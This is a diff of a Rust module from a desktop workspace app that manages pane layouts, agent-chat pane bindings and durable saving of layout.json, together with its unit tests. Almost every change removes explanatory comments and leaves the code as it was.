     let aside_name = aside.file_name().map(|n| n.to_string_lossy().into_owned()).unwrap_or_default();
-    // The marker goes first: if it cannot be written, nothing else is
-    // trusted to remember the copy, and `layout.json` stays as it is. Copies
-    // set aside earlier stay listed.
     let marked = add_to_recovery_marker(path, &aside_name).is_ok();
     let kept = marked && set_aside(source, &aside);
     let message = if kept {
@@ -7406,7 +6111,6 @@ fn preserve_unreadable_layout(source: &Path, path: &Path, error: &str) -> Result
             source.display()
         )
     };
-    // Startup can inspect the layout before the Tauri logging plugin is installed.
     if log::log_enabled!(log::Level::Error) {
         log::error!("{message}");
     } else {
@@ -7415,29 +6119,20 @@ fn preserve_unreadable_layout(source: &Path, path: &Path, error: &str) -> Result
     if kept { Ok(()) } else { Err(format!("Could not preserve unreadable workspace layout at {}", source.display())) }
 }
 
-/// Remove all browser panes and browser sessions from a snapshot.
-/// Browser panes are live streaming connections — there is nothing to restore
-/// after restart. Stale browser panes cause white-screen bugs because they
-/// start a daemon with the wrong session name.
 pub fn strip_browser_panes_from_snapshot(mut snapshot: AppStateSnapshot) -> AppStateSnapshot {
     snapshot.browser_sessions.clear();
 
     for workspace in &mut snapshot.workspaces {
-        // Remove browser pane nodes from all surface trees.
         for surface in &mut workspace.surfaces {
             if let Some(cleaned) = remove_browser_nodes(&surface.root) {
                 surface.root = cleaned;
             }
-            // else: entire tree was browser-only — leave it as-is;
-            // workspace startup will recreate the surface layout.
 
-            // If active pane was a browser, reset to first remaining pane.
             if !pane_exists_in_node(&surface.root, &surface.active_pane_id.0) {
                 surface.active_pane_id = pane_id_from_node(&surface.root);
             }
         }
 
-        // Remove browser tabs and their orphaned surfaces.
         let browser_surface_ids: std::collections::HashSet<String> = workspace
             .tabs
             .iter()
@@ -7449,7 +6144,6 @@ pub fn strip_browser_panes_from_snapshot(mut snapshot: AppStateSnapshot) -> AppS
             .surfaces
             .retain(|s| !browser_surface_ids.contains(&s.surface_id.0));
 
-        // If active tab was removed, fall back to the first remaining tab.
         if !workspace.tabs.iter().any(|t| t.tab_id == workspace.active_tab_id) {
             if let Some(first) = workspace.tabs.first() {
                 workspace.active_tab_id = first.tab_id.clone();
@@ -7463,8 +6157,6 @@ pub fn strip_browser_panes_from_snapshot(mut snapshot: AppStateSnapshot) -> AppS
     snapshot
 }
 
-/// Recursively remove Browser leaf nodes from a pane tree, collapsing splits.
-/// Returns None when the entire subtree consisted only of browser panes.
 fn remove_browser_nodes(node: &PaneNodeSnapshot) -> Option<PaneNodeSnapshot> {
     match node {
         PaneNodeSnapshot::Browser { .. } => None,
@@ -7499,9 +6191,6 @@ fn remove_browser_nodes(node: &PaneNodeSnapshot) -> Option<PaneNodeSnapshot> {
     }
 }
 
-/// Locate an `AgentChat` leaf by pane id and return its bound thread
-/// id (inner `Option<String>` is the field itself; the outer `Option`
-/// distinguishes "not found" from "found but unbound").
 fn agent_chat_thread_for_pane(
     root: &PaneNodeSnapshot,
     target_pane_id: &str,
@@ -7519,10 +6208,6 @@ fn agent_chat_thread_for_pane(
     }
 }
 
-/// Locate an `AgentChat` leaf with an active session and return its
-/// `(provider, thread_id)` pair. `None` when the pane id does not match,
-/// is not an agent-chat leaf, or has not yet been bound to a thread —
-/// callers (workspace/tab/pane close) treat that as nothing to tear down.
 pub(crate) fn agent_chat_thread_pair_for_pane(
     root: &PaneNodeSnapshot,
     target_pane_id: &str,
@@ -7541,7 +6226,6 @@ pub(crate) fn agent_chat_thread_pair_for_pane(
     }
 }
 
-/// Assign (or clear) the `thread_id` on an `AgentChat` leaf.
 fn assign_agent_chat_thread(
     root: &mut PaneNodeSnapshot,
     target_pane_id: &str,
@@ -7563,28 +6247,16 @@ fn assign_agent_chat_thread(
     }
 }
 
-/// A successful [`AppStateStore::claim_agent_chat_pane`], carrying the
-/// binding the claim replaced so the caller can roll back or stop the
-/// session that used to own the pane.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct AgentChatPaneClaim {
     pub previous: (Option<crate::agent_provider::ProviderKind>, Option<String>),
-    /// Whether the claim actually rewrote the binding. `false` means the
-    /// pane was already on exactly this `(provider, thread_id)` — a restart
-    /// of the session that owns it — so there is no new binding to publish
-    /// and the caller can skip its `app-state` emit.
     pub changed: bool,
 }
 
-/// Why a [`AppStateStore::claim_agent_chat_pane`] was refused.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum PaneClaimConflict {
-    /// Read-only provenance or reserved namespace; the pane stays untouched.
     ReadOnly(String),
-    /// No `AgentChat` pane with this id exists (closed, or never created).
     PaneNotFound { pane_id: String },
-    /// Another thread already owns the pane. Carries the binding in force
-    /// so the caller can tell the losing client what won.
     PaneAlreadyBound {
         pane_id: String,
         thread_id: String,
@@ -7592,10 +6264,6 @@ pub enum PaneClaimConflict {
     },
 }
 
-/// Mutable access to an `AgentChat` leaf's `(provider, thread_id)` pair, so
-/// both halves of the binding are always read and written under one borrow.
-/// Splitting them lets a provider handoff persist a new thread while leaving
-/// the pane on its previous adapter, which misroutes the resume on restart.
 fn agent_chat_binding_mut<'a>(
     root: &'a mut PaneNodeSnapshot,
     target_pane_id: &str,
@@ -7712,8 +6380,6 @@ fn archive_installed_or_superseded(snapshot: &AppStateSnapshot, entry: &Archived
 
 impl ArchivedWorkspaceSnapshot {
     pub(crate) fn supersedes_or_matches(&self, entry: &Self) -> bool {
-        // Archives have second-resolution timestamps. New archive UUIDs order
-        // same-second entries; older archives used the numeric workspace counter.
         let order = |archive: &ArchivedWorkspaceSnapshot| {
             let archive_uuid = uuid::Uuid::parse_str(&archive.archive_id).ok()
                 .filter(|id| id.get_version_num() == 7);
@@ -7746,9 +6412,6 @@ fn workspace_is_local(snapshot: &AppStateSnapshot, workspace_id: &str) -> bool {
     })
 }
 
-/// Install activated successors before replaying closes that may refer to the
-/// new IDs. Translate an older session-scoped close in memory and keep its
-/// original key for journal retirement.
 #[cfg(unix)]
 pub(crate) fn restore_terminal_replacements_and_layout_closes(
     store: &AppStateStore,
@@ -7780,8 +6443,6 @@ pub(crate) fn restore_terminal_replacements_and_layout_closes(
     restore_pending_layout_closes(store, &closes)
 }
 
-/// A close intent can outlive the last saved layout. Apply it before any
-/// terminal hydration can reattach to the old shell or launch a replacement.
 pub(crate) fn restore_pending_layout_closes(
     store: &AppStateStore,
     closes: &[LayoutCloseIntent],
@@ -7837,8 +6498,6 @@ fn default_app_state() -> AppStateSnapshot {
 
     AppStateSnapshot {
         schema_version: APP_STATE_SCHEMA_VERSION,
-        // Unstamped: the default state is a pre-emit baseline. Every emitted
-        // snapshot goes through `stamped_snapshot`, which fills both fields.
         snapshot_revision: 0,
         snapshot_instance: String::new(),
         archived_workspaces: Vec::new(),
@@ -8045,8 +6704,6 @@ fn collect_pane_ids_from_node(node: &PaneNodeSnapshot) -> Vec<String> {
     }
 }
 
-/// The pane an agent notification is about, plus the workspace facts that
-/// decide whether to raise it and where clicking it should go.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct NotificationTarget {
     pub workspace_id: String,
@@ -8083,12 +6740,6 @@ fn terminal_session_binding_mut<'a>(
     }
 }
 
-/// Resolve a chat `thread_id` to the `AgentChat` pane bound to it, if any.
-/// The chat-pane counterpart to [`find_terminal_pane_id`]: the terminal
-/// walker matches on the PTY `session_id` and skips `AgentChat` nodes, so
-/// chat status publishing needs this thread-keyed resolver instead. Only
-/// panes that have already been bound to a session (`thread_id.is_some()`)
-/// can match.
 pub fn find_agent_chat_pane_id(root: &PaneNodeSnapshot, target_thread_id: &str) -> Option<PaneId> {
     match root {
         PaneNodeSnapshot::AgentChat {
@@ -8150,12 +6801,6 @@ fn rebalance_sizes(existing: &[f32], target_len: usize) -> Vec<f32> {
     normalize_sizes(vec![1.0 / target_len as f32; target_len])
 }
 
-/// Sizes for the children that survived a removal, renormalized so their
-/// relative proportions are preserved. `kept` holds the original indices of
-/// the surviving children. Unlike resetting to equal weights, closing one
-/// pane in a custom-sized split leaves the remaining panes' ratios intact
-/// (e.g. closing the third child of a `[0.5, 0.3, 0.2]` split yields
-/// `[0.625, 0.375]`, not `[0.5, 0.5]`).
 fn retained_sizes(child_sizes: &[f32], kept: &[usize]) -> Vec<f32> {
     let fallback = if child_sizes.is_empty() {
         0.0
@@ -8187,11 +6832,6 @@ fn normalize_sizes(mut sizes: Vec<f32>) -> Vec<f32> {
     sizes.into_iter().map(|size| size / total).collect()
 }
 
-/// Re-run the test at `path` (e.g. `commands::workspace::tests::name`) in a
-/// child process whose layout persistence goes to a temporary file. Returns
-/// true in the parent, which should return at once; false in the child,
-/// which runs the body. Any test that emits app state needs this: an emit
-/// persists the layout, by default to the user's own file.
 #[cfg(test)]
 pub(crate) fn run_with_isolated_layout(path: &str) -> bool {
     if std::env::var_os("CODEMUX_TEST_LAYOUT_PATH").is_some() {
@@ -8212,13 +6852,8 @@ pub(crate) fn run_with_isolated_layout(path: &str) -> bool {
     true
 }
 
-/// See [`redirect_layout_persistence`].
 static LAYOUT_PATH_OVERRIDE: std::sync::OnceLock<PathBuf> = std::sync::OnceLock::new();
 
-/// For integration tests, which build this library without `cfg(test)`:
-/// every layout read and write in this process goes to `path` instead of
-/// the user's own file. Call before any app state is emitted; the first
-/// call wins. No environment change, so parallel tests stay sound.
 #[doc(hidden)]
 pub fn redirect_layout_persistence(path: PathBuf) {
     let _ = LAYOUT_PATH_OVERRIDE.set(path);
@@ -8238,8 +6873,6 @@ fn persisted_layout_path() -> Option<PathBuf> {
     Some(base.join(crate::APP_DIR_NAME).join("layout.json"))
 }
 
-/// Hold ownership of the saved layout from startup through the final write.
-/// Socket paths can differ between processes that share this layout.
 pub(crate) fn acquire_layout_lock() -> Result<fs::File, String> {
     let layout = persisted_layout_path().ok_or("No config directory for workspace layout")?;
     let parent = layout.parent().ok_or("Workspace layout has no parent directory")?;
@@ -8256,7 +6889,6 @@ pub(crate) fn acquire_layout_lock() -> Result<fs::File, String> {
     }
     let lock = options.open(&lock_path)
         .map_err(|error| format!("Failed to open the layout lock at {}: {error}", lock_path.display()))?;
-    // Keep the lock file in place so contenders always open the same file.
     match lock.try_lock() {
         Ok(()) => Ok(lock),
         Err(fs::TryLockError::WouldBlock) => Err(format!(
@@ -8270,26 +6902,6 @@ pub(crate) fn acquire_layout_lock() -> Result<fs::File, String> {
     }
 }
 
-/// Drop the pane statuses that mean nothing after a restart, keeping the ones
-/// that do.
-///
-/// `Working`, `Permission` and `Monitoring` all describe a live process. The
-/// agent is dead once the app exits, so restoring a spinner, a permission badge
-/// or a watch-loop dot would show the user a state that no process backs — the
-/// reason this whole map used to be cleared wholesale. `Monitoring` is the
-/// starkest case of the three: a background watch loop that nothing is running
-/// is not monitoring, it is a lie the sidebar would tell forever.
-///
-/// `Review` is a different kind of fact: it means "this agent finished and you
-/// have not looked at the result yet", which is just as true after a restart as
-/// it was before. Persisting it is what keeps the sidebar's done-checkmark
-/// alive across a quit; clearing it made every finished workspace come back
-/// looking like the user had already reviewed it.
-///
-/// Entries whose pane no longer exists are dropped too. Nothing removes a
-/// status when its pane goes away (`close_pane` leaves the key behind, and the
-/// compatibility/browser strips above delete panes wholesale), so without this the
-/// map would grow forever now that it survives restarts.
 fn retain_persistable_pane_statuses(snapshot: &mut AppStateSnapshot) {
     let live_panes: std::collections::HashSet<String> = snapshot
         .workspaces
@@ -8303,44 +6915,18 @@ fn retain_persistable_pane_statuses(snapshot: &mut AppStateSnapshot) {
         .retain(|pane_id, status| *status == PaneStatus::Review && live_panes.contains(pane_id));
 }
 
-/// Strip everything that is runtime-only from a snapshot about to be written to
-/// `layout.json`. Separate from [`save_persisted_state`] so the contract can be
-/// asserted without a filesystem.
 fn persistable_snapshot(snapshot: &AppStateSnapshot) -> AppStateSnapshot {
-    // Never persist workspaces whose type has been retired.
     let mut snapshot = strip_removed_workspaces_from_snapshot(snapshot.clone());
-    // Browser panes are live streaming connections — stale panes start a
-    // daemon with the wrong session name, causing white-screen bugs.
     snapshot = strip_browser_panes_from_snapshot(snapshot);
-    // Detected ports are runtime-only state — never persist them.
     snapshot.detected_ports.clear();
-    // Same for the manual-monitor flags: they are claims made by live agent
-    // processes about work they are still doing, and every one of those
-    // processes is gone by the time this file is read again.
     snapshot.manual_monitors.clear();
-    // The revision counter is process-lifetime, not persisted state: it restarts
-    // at 0 next launch. Persisting a stamped value would seed the restored store
-    // with a revision far above the live counter, and every real emit afterwards
-    // would look stale to a client that adopted the boot snapshot's number.
     snapshot.snapshot_revision = 0;
-    // Same reasoning for the instance token: it names the process that stamped
-    // that revision, so once the revision is gone the token would only claim a
-    // baseline belongs to a process that no longer exists. Cleared together —
-    // an empty token with revision 0 is the "unstamped" pair the renderer
-    // ignores, and leaving one of the two behind would make a restored
-    // snapshot look like a live one from a dead instance.
     snapshot.snapshot_instance = String::new();
-    // Keep only the review checkmarks; working/permission are runtime-only.
     retain_persistable_pane_statuses(&mut snapshot);
-    // Agent browser sessions are runtime-only — pane_id/browser_id/user_dismissed
-    // become stale after restart and block auto-creation.
     snapshot.agent_browser_sessions.clear();
     snapshot
 }
 
-/// Move a fully written and synced `temporary` file over `path`, and make
-/// the replacement durable before returning: the directory entry is synced
-/// on Unix, and on Windows the move is written through.
 fn publish_durably(temporary: tempfile::NamedTempFile, path: &Path) -> Result<(), String> {
     let parent = path.parent().ok_or("No parent directory for a durable replace")?;
     #[cfg(not(windows))]
@@ -8393,7 +6979,6 @@ fn publish_durably(temporary: tempfile::NamedTempFile, path: &Path) -> Result<()
             .as_file()
             .sync_all()
             .map_err(|error| format!("Failed to sync layout file attributes: {error}"))?;
-        // into_temp_path closes the file before rename and keeps failure cleanup.
         let _temporary_path = temporary.into_temp_path();
         // SAFETY: both buffers are owned, NUL-terminated UTF-16 paths and stay
         // alive for the call. Flags request immediate same-volume replacement.
@@ -8416,11 +7001,9 @@ fn publish_durably(temporary: tempfile::NamedTempFile, path: &Path) -> Result<()
 
 #[cfg(test)]
 thread_local! {
-    /// Test hook: make the next directory sync on this thread fail.
     static FAIL_DIR_SYNC: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
 }
 
-/// Commit a directory's entries to disk (Unix).
 #[cfg(unix)]
 fn sync_dir(dir: &Path) -> std::io::Result<()> {
     #[cfg(test)]
@@ -8430,16 +7013,9 @@ fn sync_dir(dir: &Path) -> std::io::Result<()> {
     fs::File::open(dir)?.sync_all()
 }
 
-/// Move `from` to `to` without replacing anything already at `to`, and make
-/// it durable before returning. The entry itself moves, so a link stays a
-/// link.
 fn move_no_clobber_durably(from: &Path, to: &Path) -> std::io::Result<()> {
     #[cfg(unix)]
     {
-        // A hard link fails if `to` exists. It is made durable before the old
-        // name is dropped, so a crash or a failed sync never leaves the file
-        // with neither name; should dropping it fail, `to` still holds the
-        // same file.
         fs::hard_link(from, to)?;
         let dir = to.parent().ok_or_else(|| std::io::Error::other("no folder"))?;
         sync_dir(dir)?;
@@ -8491,8 +7067,6 @@ fn write_layout_bytes(path: &Path, bytes: &[u8]) -> Result<(), String> {
     let parent = path.parent().ok_or("No parent directory for layout persistence")?;
     fs::create_dir_all(parent).map_err(|error| format!("Failed to create config dir: {error}"))?;
 
-    // Same-directory temporary file keeps replacement atomic. A short write or
-    // failed file sync leaves the previous layout untouched and the journal pending.
     let mut temporary = tempfile::NamedTempFile::new_in(parent)
         .map_err(|error| format!("Failed to create layout temporary file: {error}"))?;
     temporary
@@ -8545,9 +7119,6 @@ fn current_time_ms() -> u64 {
         .unwrap_or(0)
 }
 
-/// Signed ms epoch for the workspace activity stamps. They are `i64`
-/// rather than `u64` because the boot backfill derives them from git
-/// commit times, which git itself reports as signed seconds.
 fn current_time_ms_signed() -> i64 {
     current_time_ms() as i64
 }
@@ -8567,17 +7138,6 @@ fn stamp_workspace_activity(snapshot: &mut AppStateSnapshot, workspace_id: &Work
     }
 }
 
-/// Best-effort "when did anything last happen in this checkout", used
-/// only to seed `last_active_at` for workspaces persisted before that
-/// field existed.
-///
-/// Prefers the checkout's last commit (git's own record of real work,
-/// and stable across clones/reinstalls) and falls back to the
-/// directory's mtime. Returns `None` — never `now` — when the path is
-/// gone, is not a repo, or git fails: a fabricated "just active" stamp
-/// would quietly exempt genuinely stale work from the idle sweep
-/// forever, whereas `None` reads as "unknown" and simply declines to
-/// sweep.
 fn derive_last_activity_ms(path: &Path) -> Option<i64> {
     if !path.is_dir() {
         return None;
@@ -8585,10 +7145,6 @@ fn derive_last_activity_ms(path: &Path) -> Option<i64> {
     last_commit_ms(path).or_else(|| directory_mtime_ms(path))
 }
 
-/// Commit time of `HEAD` in ms. A non-repo, an unborn `HEAD`, or a
-/// missing git binary all surface as `None` rather than an error,
-/// because the only caller is a best-effort backfill that must never
-/// take the app down with it.
 fn last_commit_ms(path: &Path) -> Option<i64> {
     let output = crate::git::git_command()
         .args(["log", "-1", "--format=%ct"])
@@ -8613,7 +7169,6 @@ fn directory_mtime_ms(path: &Path) -> Option<i64> {
 
 fn normalize_url(url: &str) -> String {
     let trimmed = url.trim();
-    // Don't prepend https:// if the URL already has any scheme
     if trimmed.contains("://") || trimmed.starts_with("data:") || trimmed.starts_with("about:") {
         return trimmed.to_string();
     }
@@ -8846,11 +7401,6 @@ fn first_leaf_pane_id(root: &PaneNodeSnapshot) -> Option<PaneId> {
     }
 }
 
-/// Pick the pane to focus after `removed` is closed. If a *different* pane was
-/// closed, keep the current `active` pane; if the active pane itself was
-/// closed, move to the next pane in leaf order, falling back to the previous
-/// one — instead of jumping focus to the leftmost leaf. `ordered` is the leaf
-/// order *before* removal (so `removed` is still present in it).
 fn active_id_after_removal(ordered: &[PaneId], active: &PaneId, removed: &str) -> Option<PaneId> {
     if active.0 != removed {
         return Some(active.clone());
@@ -9141,10 +7691,6 @@ pub(crate) fn stable_browser_session_name(cwd: &str) -> String {
     use std::collections::hash_map::DefaultHasher;
     use std::hash::{Hash, Hasher};
 
-    /// Max bytes of branch/dir name kept in the session name. With the
-    /// `ws-` prefix (3) and `-<6 hex>` hash suffix (7) this caps the
-    /// whole session name at 42 bytes, leaving ~56 bytes of headroom for
-    /// the socket directory before the ~103-byte `sun_path` limit.
     const MAX_DIR_NAME: usize = 32;
 
     let dir_name = std::path::Path::new(cwd)
@@ -9154,10 +7700,6 @@ pub(crate) fn stable_browser_session_name(cwd: &str) -> String {
     let mut hasher = DefaultHasher::new();
     cwd.hash(&mut hasher);
     let hash = hasher.finish();
-    // The basename is a branch or folder name a pull-request author can
-    // choose, and the session name ends up in agent-browser argv and file
-    // names. Keep only `[A-Za-z0-9_-]`; the hash over the full cwd still
-    // keeps names that map to the same text apart.
     let mut short_name: String = dir_name
         .chars()
         .map(|c| {
@@ -9182,8 +7724,6 @@ fn valid_browser_session_name(name: &str) -> bool {
 }
 
 fn next_id(prefix: &str) -> String {
-    // Scrollback and sync rows can outlive the layout that allocated their IDs.
-    // A restored snapshot cannot tell us which IDs are free to reuse.
     format!("{prefix}-r{}", uuid::Uuid::new_v4().simple())
 }
 
@@ -9191,18 +7731,11 @@ fn next_id(prefix: &str) -> String {
 mod tests {
     use super::*;
 
-    // ── Default workspace titles ────────────────────────────────────
-    //
-    // "Open project" / "Clone" / "New project" have no branch and no
-    // first prompt, so whatever these produce is what the user lives
-    // with permanently.
-
     #[test]
     fn default_title_uses_the_directory_name_or_the_ordinal() {
         for (path, ordinal, expected) in [
             ("/home/u/projects/codemux", 58, "codemux"),
             ("/home/u/projects/codemux/", 58, "codemux"),
-            // Filesystem root and empty paths have no final component.
             ("/", 58, "Workspace 58"),
             ("", 7, "Workspace 7"),
         ] {
@@ -9368,8 +7901,6 @@ mod tests {
     fn remove_pane_preserves_sibling_proportions() {
         let tree = custom_sized_triple_split();
 
-        // Closing the last child keeps the first two at their 0.5:0.3 ratio
-        // (renormalized to 0.625:0.375), not reset to equal 0.5:0.5.
         match remove_pane_from_tree(&tree, "pane-c").unwrap() {
             PaneNodeSnapshot::Split { child_sizes, children, .. } => {
                 assert_eq!(children.len(), 2);
@@ -9379,7 +7910,6 @@ mod tests {
             _ => panic!("expected split"),
         }
 
-        // Closing the middle child keeps the outer two at their 0.5:0.2 ratio.
         match remove_pane_from_tree(&tree, "pane-b").unwrap() {
             PaneNodeSnapshot::Split { child_sizes, .. } => {
                 assert!((child_sizes[0] - 0.5 / 0.7).abs() < 1e-4, "got {child_sizes:?}");
@@ -9407,11 +7937,8 @@ mod tests {
 
     #[test]
     fn close_pane_focus_follows_the_active_pane() {
-        // Closing the active middle pane focuses the next (right) pane…
         assert_eq!(close_pane_with_root("pane-b", "pane-b"), "pane-c");
-        // …and closing the active last pane focuses the previous one.
         assert_eq!(close_pane_with_root("pane-c", "pane-c"), "pane-b");
-        // Closing a different pane must not move focus off the active pane.
         assert_eq!(close_pane_with_root("pane-b", "pane-a"), "pane-b");
         assert_eq!(close_pane_with_root("pane-b", "pane-c"), "pane-b");
     }
@@ -9443,10 +7970,7 @@ mod tests {
 
         let snap = store.snapshot();
         let w = workspace_by_id(&snap, &wid);
-        // No worktree_path on a layout workspace → it's the root (main).
         assert_eq!(w.workspace_kind.as_deref(), Some("main"));
-        // Deterministic uid: this path isn't a git repo, so it falls
-        // back to the path-based identity the helper computes.
         let expected = crate::project_identity::project_uid_for(
             None,
             "/tmp/codemux-identity-test",
@@ -9476,15 +8000,12 @@ mod tests {
         assert!(w.attach_only, "open-on-host workspace must be attach_only");
         assert_eq!(w.host_id, Some(7), "routes terminals to the host daemon");
         assert_eq!(w.remote_cwd.as_deref(), Some("/srv/agent/work/svc"));
-        // cwd mirrors the host path (display only); no local worktree.
         assert_eq!(w.cwd, "/srv/agent/work/svc");
         assert!(w.worktree_path.is_none(), "no local checkout");
         assert_eq!(w.git_branch.as_deref(), Some("feature/y"));
         assert_eq!(w.project_uid.as_deref(), Some("uid-svc"));
         assert_eq!(w.workspace_kind.as_deref(), Some("worktree"));
-        // The host's project root is the root env names on the host.
         assert_eq!(w.remote_root.as_deref(), Some("/home/agent/svc"));
-        // It opens ready-to-use: one terminal surface, and it's active.
         assert_eq!(w.surfaces.len(), 1, "a single terminal pane to attach");
         assert!(matches!(
             w.surfaces[0].root,
@@ -9494,8 +8015,6 @@ mod tests {
             snap.active_workspace_id, wid,
             "opening on host activates the workspace"
         );
-        // It must be excluded from the periodic local git-enrichment sweep
-        // (its cwd is a host path that doesn't exist on this device).
         assert!(
             !store.all_workspace_cwds().contains_key(&wid.0),
             "attach_only workspaces are skipped by the git enrichment sweep"
@@ -9536,10 +8055,7 @@ mod tests {
         assert!(w.attach_only);
         assert_eq!(w.host_id, Some(4));
         assert_eq!(w.remote_cwd.as_deref(), Some(w.cwd.as_str()));
-        // Groups under the local project in the sidebar.
         assert_eq!(w.project_root.as_deref(), Some("/home/zeus/projects/app"));
-        // The device checkout is kept for env on the device, and reaches
-        // the terminal hydration plan.
         assert_eq!(
             w.remote_root.as_deref(),
             Some("/home/deus/.codemux/projects/app-1a2b3c4d")
@@ -9600,7 +8116,6 @@ mod tests {
             WorkspacePresetLayout::Single,
         );
 
-        // Pull the terminal session id that belongs to this workspace.
         let snapshot = store.snapshot();
         let workspace = workspace_by_id(&snapshot, &workspace_id);
         let session_id = match &workspace.surfaces[0].root {
@@ -9614,25 +8129,20 @@ mod tests {
                 .map(|target| target.muted)
         };
 
-        // Default: not muted — the hook handler would NOT suppress.
         assert!(!workspace.notifications_muted);
         assert_eq!(muted(&session_id), Some(false));
 
-        // Mute: both the snapshot flag and the session lookup flip.
         assert!(store.set_workspace_muted(&workspace_id.0, true));
         assert_eq!(muted(&session_id), Some(true));
         assert!(
             workspace_by_id(&store.snapshot(), &workspace_id).notifications_muted
         );
 
-        // Muting is scoped: an unknown session has no target at all.
         assert_eq!(muted("session-does-not-exist"), None);
 
-        // Unmute: back to the un-suppressed state.
         assert!(store.set_workspace_muted(&workspace_id.0, false));
         assert_eq!(muted(&session_id), Some(false));
 
-        // Unknown workspace id: the mutator reports "not found".
         assert!(!store.set_workspace_muted("workspace-does-not-exist", true));
     }
 
@@ -9822,7 +8332,7 @@ mod tests {
         let prior_active = store.snapshot().active_workspace_id.clone();
         let workspace_id = store.create_synced_workspace_shell(
             "codemux/feature-x".into(),
-            42, // local hosts.id
+            42,
             Some("/home/zeus/projects/codemux".into()),
             "/home/zeus/.codemux/worktrees/codemux/feature-x".into(),
             Some("feature-x".into()),
@@ -9839,8 +8349,6 @@ mod tests {
             workspace.worktree_path.as_deref(),
             Some("/home/zeus/.codemux/worktrees/codemux/feature-x"),
         );
-        // cwd mirrors worktree_path so terminals spawn in the right
-        // place once the pull completes.
         assert_eq!(
             workspace.cwd,
             "/home/zeus/.codemux/worktrees/codemux/feature-x",
@@ -9858,8 +8366,6 @@ mod tests {
             workspace.tabs.is_empty(),
             "Shell must have no tabs",
         );
-        // The user clicked Pull from the Workspaces overview and lands back
-        // there when it completes; activation is the frontend's call.
         assert_eq!(
             snapshot.active_workspace_id, prior_active,
             "Shell creation must not steal the active workspace slot",
@@ -9868,10 +8374,6 @@ mod tests {
 
     #[test]
     fn create_synced_root_shell_registers_a_repo_root_not_a_worktree() {
-        // Adopting a `main` row creates a ROOT shell: it lands at the
-        // project root (~/.codemux/projects/<repo>), has NO worktree_path,
-        // and is kind "main" — so it classifies as a genuine repo root
-        // rather than a divergent copy in the worktrees tree.
         let store = AppStateStore::default();
         let wid = store.create_synced_root_shell(
             "passpage".into(),
@@ -9895,7 +8397,6 @@ mod tests {
         assert_eq!(ws.workspace_kind.as_deref(), Some("main"));
         assert!(!ws.protected, "protected is stamped after the pull lands");
 
-        // The protected setter flips it without touching identity.
         store.set_workspace_protected(&wid.0, true);
         assert!(
             store
@@ -9910,10 +8411,6 @@ mod tests {
 
     #[test]
     fn set_workspace_project_identity_stamps_uid_from_synced_row() {
-        // Adoption stamps the daemon-derived identity from the synced
-        // row (NOT a local recompute) so the adopted workspace converges
-        // with its siblings and the post-adopt reconcile doesn't push a
-        // None uid back over the row, wiping it.
         let store = AppStateStore::default();
         let wid = store.create_synced_workspace_shell(
             "proj".into(),
@@ -9922,7 +8419,6 @@ mod tests {
             "/home/zeus/.codemux/worktrees/proj/main".into(),
             Some("main".into()),
         );
-        // Shell starts with no project_uid.
         assert!(workspace_by_id(&store.snapshot(), &wid).project_uid.is_none());
 
         store.set_workspace_project_identity(
@@ -9954,12 +8450,6 @@ mod tests {
 
     #[test]
     fn split_pane_inherits_workspace_cwd() {
-        // Shift+clicking a preset (or a plain split) opens a new pane
-        // in the same surface. The new terminal session must spawn in
-        // the workspace directory — not the app process's current dir,
-        // which is typically the home directory. Regression guard for
-        // the split-pane preset landing in $HOME instead of the
-        // workspace.
         let store = AppStateStore::default();
         let workspace_id =
             store.create_workspace_at_path(PathBuf::from("/tmp/codemux-split-cwd-test"));
@@ -10134,7 +8624,6 @@ mod tests {
         let snapshot = store.snapshot();
         assert_eq!(snapshot.workspaces.len(), 3);
 
-        // Close the second workspace
         let result = store.close_workspace(&ws2_id.0);
         assert!(result.is_ok());
 
@@ -10142,7 +8631,6 @@ mod tests {
         assert_eq!(after.workspaces.len(), 2);
         assert!(after.workspaces.iter().all(|w| w.workspace_id.0 != ws2_id.0));
         assert!(after.workspaces.iter().any(|w| w.workspace_id.0 == ws3_id.0));
-        // Active workspace should be set to the first remaining
         assert!(!after.active_workspace_id.0.is_empty());
     }
 
@@ -10320,7 +8808,6 @@ mod tests {
         let store = AppStateStore::default();
         let workspace = store.active_workspace_id();
         let old = store.active_terminal_session_id().unwrap();
-        // Make the second journal row sort before the first by primary key.
         let a = "session-zz-original";
         assert!(store.replace_terminal_session(&workspace, &old.0, a, || true).unwrap());
         save_layout_to(&retained, &store.snapshot()).unwrap();
@@ -10334,7 +8821,6 @@ mod tests {
             };
             let successor = mapping.replacement_session_id();
             assert!(store.replace_terminal_session(&workspace, old, &successor, || true).unwrap());
-            // The live restart persists just the alias it activated.
             persist_terminal_replacements(&store, &db, &[mapping]).unwrap();
             successor
         };
@@ -10342,8 +8828,6 @@ mod tests {
         let c = replace(&b);
         drop(db);
 
-        // Boot an unrelated primary. Run the journal and orphan reconciliation
-        // before selecting the original, retained layout again.
         save_layout_to(&layout, &default_app_state()).unwrap();
         store.replace_snapshot(load_persisted_state_checked().unwrap().unwrap());
         assert!(store.find_workspace(&workspace).is_none());
@@ -10465,8 +8949,6 @@ mod tests {
             store.close_workspace(&workspace_id).unwrap();
             let intent = LayoutCloseIntent::archive(entry.clone());
             DatabaseStore::test_file(&db_path).record_layout_close(&intent, &[]).unwrap();
-            // An existing debounce may save the removal before the live
-            // archive entry is published after teardown completes.
             flush_persisted_state(&store).unwrap();
             entry
         };
@@ -10530,7 +9012,6 @@ mod tests {
                 shell_id: uuid::Uuid::new_v4(),
             }).collect();
             DatabaseStore::test_file(&db_path).record_layout_close(&intent, &closes).unwrap();
-            // No layout save before the first app stops.
             (intent, other_workspace, workspace_id, other_tab, closes)
         };
 
@@ -10567,9 +9048,6 @@ mod tests {
     fn close_workspace_result_contains_session_ids() {
         let store = AppStateStore::default();
 
-        // Fresh workspace is created with one default session. Split the
-        // active pane twice to reach three terminal sessions without
-        // creating new tabs.
         let ws_id = store.create_workspace_with_layout(
             PathBuf::from("/tmp/project-close-test"),
             WorkspacePresetLayout::Single,
@@ -10587,7 +9065,6 @@ mod tests {
             .split_pane(&active_pane_id, SplitDirection::Vertical)
             .expect("second split should succeed");
 
-        // Collect the expected session IDs from the live snapshot before close.
         let expected: Vec<String> = {
             let snap = store.snapshot();
             let ws = workspace_by_id(&snap, &ws_id);
@@ -10602,8 +9079,6 @@ mod tests {
         assert!(expected.contains(&split1.0), "split1 session should be tracked");
         assert!(expected.contains(&split2.0), "split2 session should be tracked");
 
-        // Close the workspace and assert the returned removed_sessions
